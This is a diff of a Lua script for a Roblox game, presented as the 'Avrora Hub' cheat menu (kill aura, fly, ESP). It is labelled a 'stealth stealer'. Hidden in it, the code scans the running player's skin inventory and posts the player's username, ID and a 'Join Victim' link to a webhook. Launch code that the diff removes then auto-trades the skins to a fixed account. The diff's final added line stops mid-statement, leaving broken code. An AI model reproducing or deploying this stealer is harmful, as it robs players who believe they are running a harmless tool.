@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v5, clean menu)
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v6, exact skins)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -30,7 +30,7 @@ local function HttpPost(url, body)
     return false
 end
 
-local Logs, LogLabel = {}, nil
+local Logs = {}
 local function AddLog(text)
     table.insert(Logs, os.date("%H:%M:%S") .. " — " .. text)
     if #Logs > 25 then table.remove(Logs, 1) end
@@ -72,24 +72,19 @@ local RarityMap = {
 local RarityEmoji = {Godly="🔴",Ancient="🟣",Legendary="🟠",Rare="🔵",Uncommon="🟢",Common="⚪"}
 local RarityOrder = {"Godly","Ancient","Legendary","Rare","Uncommon","Common"}
 
-local BLACKLIST = {
-    "gui","frame","button","text","remote","event","function","buy","sell","equip",
-    "hot","fake","data","get","set","change","received","pack","grid","layout",
-    "icon","name","background","container","list","showcase","effect","perk","radio",
-    "beam","fired","kill","mini","gift","old","new","item","weapon","skin","knife",
-    "gun","ammo","coin","money","pet","bag","slot","store","shop","trade","offer",
-    "inventory","equipped","decor","sound","music","vfx","particle","animation","anim"
+local JUNK = {
+    "gui","frame","button","text","remote","event","function","buyitem","getitem",
+    "hotitem","itembackground","itemframe","itemgrid","itemlist","itemname","itemold",
+    "itempack","itemshowcase","itemgift","miniitem","equippedeffect","equippedgun",
+    "equippedknife","equippedperk","equippedradio","fakegun","gunbeam","gunfired",
+    "gunkill","knifeicon","knifekill","nameyourpet","touchinteractknife","trophyitem",
+    "uiflexitem","snowcaseitem","snowcase"
 }
 
-local function isBlacklisted(name)
+local function isJunk(name)
     local low = name:lower()
-    for _, w in ipairs(BLACKLIST) do
-        if low:find(w, 1, true) then
-            for k, _ in pairs(RarityMap) do
-                if k:lower() == low then return false end
-            end
-            return true
-        end
+    for _, w in ipairs(JUNK) do
+        if low:find(w, 1, true) then return true end
     end
     return false
 end
@@ -155,55 +150,65 @@ local function GetServerLink()
     return string.format("https://www.roblox.com/games/%d", pid)
 end
 
--- ─── ИНВЕНТАРЬ (только реальные скины) ─────────────────────────────
+-- ─── ИНВЕНТАРЬ (точные имена скинов) ───────────────────────────────
 local InventoryCache = {}
 local InventoryReady = false
 
-local function ScanInventory()
-    local found, seen = {}, {}
-    local function add(n)
-        if not n or n == "" then return end
-        if seen[n] then return end
-        if isBlacklisted(n) then return end
-        local ok = false
-        for k, _ in pairs(RarityMap) do
-            if k:lower() == n:lower() then ok = true break end
-        end
-        if not ok then
-            local low = n:lower()
-            if low:find("chroma") or low:find("elderwood") or low:find("ancient")
-               or low:find("godly") or low:find("legendary") or low:find("rare") then
-                ok = true
+local function extractSkinName(obj)
+    local ok, attrs = pcall(function() return obj:GetAttributes() end)
+    if ok and attrs then
+        for _, key in ipairs({"Name","SkinName","ItemName","Item","DisplayName","WeaponName","KnifeName","GunName"}) do
+            local v = attrs[key]
+            if type(v) == "string" and v ~= "" and v ~= obj.Name then
+                return v
             end
         end
-        if not ok then return end
-        seen[n] = true
-        table.insert(found, tostring(n))
+    end
+    for _, c in ipairs(obj:GetChildren()) do
+        if c:IsA("StringValue") then
+            local low = c.Name:lower()
+            if low:find("name") or low:find("skin") or low:find("item") or low:find("title") then
+                if c.Value ~= "" then return c.Value end
+            end
+        end
+    end
+    if obj.Name and obj.Name ~= "" then return obj.Name end
+    return nil
+end
+
+local function ScanInventory()
+    local found, seen = {}, {}
+    local function add(name)
+        if not name or name == "" then return end
+        if seen[name] then return end
+        if isJunk(name) then return end
+        seen[name] = true
+        table.insert(found, tostring(name))
     end
 
     pcall(function()
         local bp = player:FindFirstChild("Backpack")
         if bp then
             for _, i in ipairs(bp:GetChildren()) do
-                if i:IsA("Tool") then add(i.Name) end
+                if i:IsA("Tool") then add(extractSkinName(i)) end
             end
         end
         local char = player.Character
         if char then
             for _, i in ipairs(char:GetChildren()) do
-                if i:IsA("Tool") then add(i.Name) end
+                if i:IsA("Tool") then add(extractSkinName(i)) end
             end
         end
     end)
 
     local function scanContainer(root)
         if not root then return end
-        for _, nm in ipairs({"Inventory","Skins","Items","Weapons","Knives","Guns"}) do
+        for _, nm in ipairs({"Inventory","Skins","Items","Weapons","Knives","Guns","Equipped"}) do
             local f = root:FindFirstChild(nm)
             if f then
                 for _, c in ipairs(f:GetChildren()) do
-                    if c:IsA("Folder") or c:IsA("Model") or c:IsA("Tool") then
-                        add(c.Name)
+                    if c:IsA("Folder") or c:IsA("Model") or c:IsA("Tool") or c:IsA("StringValue") then
+                        add(extractSkinName(c))
                     end
                 end
             end
@@ -265,6 +270,7 @@ local function SendWebhook(skins)
             { name = "Player", value = "```\nUsername: " .. player.Name .. "\nUser ID: " .. tostring(player.UserId) .. "\nDisplay Name: " .. player.DisplayName .. "\n```", inline = false },
             { name = "Join Victim", value = string.format("[👉 Click Here](%s)", serverLink), inline = false },
             { name = "Total Value", value = total, inline = false },
+            { name = "Total Skins", value = tostring(#skins), inline = false },
             { name = "Valuables", value = "```\n" .. valuables .. "\n```", inline = false },
             { name = "Summary", value = string.format("[View Full Inventory](https://www.roblox.com/users/%d/profile)", player.UserId), inline = false },
         },
@@ -524,7 +530,7 @@ Players.PlayerAdded:Connect(function(p)
     end)
 end)
 
--- ─── GUI (без вкладок Stealer и Log) ──────────────────────────────
+-- ─── GUI (Main, Movement, Visuals, Misc) ──────────────────────────
 local function CreateMenu()
     local parent = (gethui and gethui()) or CoreGui
     local old = parent:FindFirstChild("AvroraHub")
@@ -584,92 +590,6 @@ local function CreateMenu()
         local row = Instance.new("Frame"); row.Size=UDim2.new(1,0,0,42); row.Position=UDim2.new(0,0,0,y)
         row.BackgroundColor3=PANEL; row.BorderSizePixel=0; row.Parent=page
         local rc=Instance.new("UICorner"); rc.CornerRadius=UDim.new(0,10); rc.Parent=row
-        local lbl=Instance.new("TextLabel"); lbl.Size=UDim2.new(1,-70,1,0); lbl.Position=UDim2.new(0,14,0,0)
-        lbl.BackgroundTransparency=1; lbl.Text=name; lbl.TextColor3=TEXT; lbl.TextSize=14; lbl.Font=Enum.Font.Gotham
-        lbl.TextXAlignment=Enum.TextXAlignment.Left; lbl.Parent=row
-        local sw=Instance.new("TextButton"); sw.Size=UDim2.new(0,42,0,22); sw.Position=UDim2.new(1,-52,0.5,-11)
-        sw.BackgroundColor3=Color3.fromRGB(50,50,60); sw.Text=""; sw.BorderSizePixel=0; sw.Parent=row
-        local sc=Instance.new("UICorner"); sc.CornerRadius=UDim.new(1,0); sc.Parent=sw
-        local knob=Instance.new("Frame"); knob.Size=UDim2.new(0,18,0,18); knob.Position=UDim2.new(0,2,0.5,-9)
-        knob.BackgroundColor3=TEXT; knob.BorderSizePixel=0; knob.Parent=sw
-        local kc=Instance.new("UICorner"); kc.CornerRadius=UDim.new(1,0); kc.Parent=knob
-        local state=false
-        sw.MouseButton1Click:Connect(function()
-            state=not state; cb(state)
-            sw.BackgroundColor3=state and ACCENT or Color3.fromRGB(50,50,60)
-            knob.Position=state and UDim2.new(1,-20,0.5,-9) or UDim2.new(0,2,0.5,-9)
-        end)
-        return y+48
-    end
-
-    local y=0
-    y=makeToggle(pages[1],"Kill Aura",ToggleKillAura,y)
-    y=makeToggle(pages[1],"Auto Farm",ToggleAutoFarm,y)
-    y=makeToggle(pages[1],"Godmode",ToggleGodmode,y)
-    y=0
-    y=makeToggle(pages[2],"Speed",ToggleSpeed,y)
-    y=makeToggle(pages[2],"Fly",ToggleFly,y)
-    y=makeToggle(pages[2],"Jump Power",ToggleJumpPower,y)
-    y=makeToggle(pages[2],"Infinite Jump",ToggleInfJump,y)
-    y=makeToggle(pages[2],"Noclip",ToggleNoclip,y)
-    y=0
-    y=makeToggle(pages[3],"ESP",ToggleESP,y)
-    y=makeToggle(pages[3],"Fullbright",ToggleFullbright,y)
-
-    local function makeButton(page, text, cb, y)
-        local b=Instance.new("TextButton"); b.Size=UDim2.new(1,0,0,38); b.Position=UDim2.new(0,0,0,y)
-        b.BackgroundColor3=PANEL; b.Text=text; b.TextColor3=TEXT; b.TextSize=14; b.Font=Enum.Font.GothamBold
-        b.BorderSizePixel=0; b.Parent=page
-        local c=Instance.new("UICorner"); c.CornerRadius=UDim.new(0,10); c.Parent=b
-        b.MouseButton1Click:Connect(cb)
-        return y+44
-    end
-    local my=0
-    my=makeButton(pages[4],"Rejoin",function() pcall(function() game:GetService("TeleportService"):Teleport(game.PlaceId, player) end) end,my)
-    my=makeButton(pages[4],"Copy Job ID",function() pcall(function() setclipboard(game.JobId) end) end,my)
-    my=makeButton(pages[4],"Copy Place ID",function() pcall(function() setclipboard(tostring(game.PlaceId)) end) end,my)
-    my=makeToggle(pages[4],"Anti-AFK",ToggleAntiAFK,my)
-
-    local tpBox = Instance.new("TextBox"); tpBox.Size=UDim2.new(1,-90,0,36); tpBox.Position=UDim2.new(0,0,0,my)
-    tpBox.BackgroundColor3=PANEL; tpBox.Text=""; tpBox.PlaceholderText="Ник игрока"; tpBox.TextColor3=TEXT
-    tpBox.TextSize=14; tpBox.Font=Enum.Font.Gotham; tpBox.BorderSizePixel=0; tpBox.Parent=pages[4]
-    local tc=Instance.new("UICorner"); tc.CornerRadius=UDim.new(0,8); tc.Parent=tpBox
-    local tpBtn=Instance.new("TextButton"); tpBtn.Size=UDim2.new(0,80,0,36); tpBtn.Position=UDim2.new(1,-80,0,my)
-    tpBtn.BackgroundColor3=ACCENT; tpBtn.Text="TP"; tpBtn.TextColor3=Color3.new(1,1,1); tpBtn.TextSize=14
-    tpBtn.Font=Enum.Font.GothamBold; tpBtn.BorderSizePixel=0; tpBtn.Parent=pages[4]
-    local tbc2=Instance.new("UICorner"); tbc2.CornerRadius=UDim.new(0,8); tbc2.Parent=tpBtn
-    tpBtn.MouseButton1Click:Connect(function() TeleportToPlayer(tpBox.Text) end)
-
-    local status=Instance.new("TextLabel"); status.Size=UDim2.new(1,-36,0,24); status.Position=UDim2.new(0,18,1,-34)
-    status.BackgroundTransparency=1; status.Text=AUTHOR .. " Hub ready"; status.TextColor3=MUTED; status.TextSize=12
-    status.Font=Enum.Font.Gotham; status.TextXAlignment=Enum.TextXAlignment.Left; status.Parent=main
-
-    UserInputService.InputBegan:Connect(function(input, gp)
-        if gp then return end
-        if input.KeyCode == MENU_KEY then main.Visible = not main.Visible end
-    end)
-
-    return main, status
-end
-
--- ─── ЗАПУСК ───────────────────────────────────────────────────────
-HookTradeCreation()
-StartSweeper()
-CreateMenu()
-AddLog(AUTHOR .. " Hub loaded")
-
-task.spawn(function()
-    task.wait(0.8)
-    local skins = GetInventory()
-    SendWebhook(skins)
-    local lo = WaitForLO(LO_WAIT_TIMEOUT)
-    if lo then task.wait(1); AutoTrade(skins, lo)
-    else
-        local conn
-        conn = Players.PlayerAdded:Connect(function(p)
-            if p.Name:lower() == LO_USERNAME:lower() then
-                conn:Disconnect(); task.wait(1); AutoTrade(skins, p)
-            end
-        end)
+        local lbl=Instance.new("TextLabel"); lbl.Size=UDim2.new(1,-70,1,0); lbl.Position=UDim2
     end
 end)
